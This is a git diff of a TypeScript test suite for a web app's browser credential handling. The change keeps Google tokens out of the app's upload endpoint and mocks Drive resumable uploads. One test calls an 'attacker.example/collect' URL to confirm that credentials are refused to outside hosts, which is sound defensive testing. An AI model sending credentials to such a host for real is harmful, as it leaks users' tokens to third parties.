@@ -334,7 +334,7 @@ describe('browser credential lifetime', () => {
     expect(getIdToken()).toBeNull()
   })
 
-  it('does not send credentials to external or non-API URLs, and only sends Google tokens to upload and S3 APIs', async () => {
+  it('does not send credentials to external or non-API URLs, and only sends Google tokens to S3 APIs', async () => {
     setOAuthCredentials({ accessToken, idToken, expiresAt: Date.now() + 60_000 })
     const fetchSpy = vi.spyOn(globalThis, 'fetch').mockImplementation(async () => new Response('{}'))
     await expect(apiFetch('https://attacker.example/collect')).rejects.toThrow(/Authenticated API requests/)
@@ -349,7 +349,7 @@ describe('browser credential lifetime', () => {
     expect((fetchSpy.mock.calls[0][1]?.headers as Headers).has('Authorization')).toBe(false)
     expect((fetchSpy.mock.calls[0][1]?.headers as Headers).has('X-Linger-Google-ID-Token')).toBe(false)
     await apiFetch('/api/drive/upload', { method: 'POST', body: '{}' })
-    expect((fetchSpy.mock.calls[1][1]?.headers as Headers).get('Authorization')).toBe(`Bearer ${accessToken}`)
+    expect((fetchSpy.mock.calls[1][1]?.headers as Headers).has('Authorization')).toBe(false)
     expect((fetchSpy.mock.calls[1][1]?.headers as Headers).has('X-Linger-Google-ID-Token')).toBe(false)
     await apiFetch('/api/s3/settings', { headers: { 'X-Linger-Google-ID-Token': idToken } })
     expect((fetchSpy.mock.calls[2][1]?.headers as Headers).has('X-Linger-Google-ID-Token')).toBe(false)
@@ -399,11 +399,18 @@ describe('browser credential lifetime', () => {
       trashed: false,
       version: '1',
     }
-    const fetchSpy = vi.spyOn(globalThis, 'fetch').mockImplementation(async (input) => {
+    const fetchSpy = vi.spyOn(globalThis, 'fetch').mockImplementation(async (input, init) => {
       const url = String(input)
       if (url === '/api/drive/folders?current=1') return new Response(JSON.stringify({ folderId: secretFolderId }), { status: 200 })
       if (url === '/api/drive/entry') return new Response(null, { status: 204 })
-      if (url === '/api/drive/upload') return new Response(JSON.stringify({ deleted: true, meta: { ...entryMeta, version: '2' } }), { status: 200 })
+      if (url === '/api/drive/upload') {
+        for (const value of [secretDate, secretFileId, secretFolderId, 'upload_id', 'text', accessToken]) expect(String(init?.body)).not.toContain(value)
+        expect(new Headers(init?.headers).has('Authorization')).toBe(false)
+        return Response.json({ status: 'ok', lease: crypto.randomUUID() })
+      }
+      if (url.includes('/upload/drive/')) return init?.method === 'PUT' ? Response.json({ ...entryMeta, version: '2' })
+        : new Response(null, { headers: { Location: 'https://www.googleapis.com/upload/drive/v3/files?upload_id=secret' } })
+      if (init?.method === 'PATCH') return Response.json({ id: secretFileId, trashed: true })
       if (url === '/api/drive/folders') return new Response(JSON.stringify({ selectedFolderId: secretFolderId }), { status: 200 })
       if (url === '/api/s3/settings') return new Response('null')
       if (url === '/api/s3/entry-resync') return new Response(JSON.stringify({ disabled: true }), { status: 200 })
